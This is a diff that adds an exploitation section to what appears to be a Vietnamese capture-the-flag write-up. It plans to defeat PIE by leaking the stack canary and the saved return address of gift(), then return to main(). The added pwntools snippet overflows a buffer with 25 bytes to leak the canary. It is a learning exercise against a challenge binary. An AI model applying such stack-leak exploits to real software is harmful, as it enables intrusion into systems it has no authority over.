@@ -10,3 +10,21 @@
 <img width="1060" height="217" alt="Screenshot 2026-12-20 234257" src="https://github.com/user-attachments/assets/71442bd4-1a1d-40d0-bb79-643a19e118a9" />
 
 - Do là PIE bật nên em định là khi leak canary sẽ leak luôn cả saved-rip của hàm gift() để lấy địa chỉ binary. Rồi ở lần read thứ 2 em sẽ return về hàm main() để chạy lại hàm gift() tiếp tục exploit
+
+# Khai thác
+### Leak Canary
+'''
+### LEAK CANARY
+payload = b'A'*25
+p.sendafter(b'> ',payload)
+p.recvuntil(b'A'*25)
+
+canary = u64(b'\x00' + p.recv(7))
+# saved_rbp = u64(p.recv(6)+b'\x00\x00')
+log.info("CANARY: " + hex(canary))
+# log.info("LEAK SAVED RBP: " + hex(saved_rbp))
+# main = saved_rbp + 0x28
+'''
+
+
+
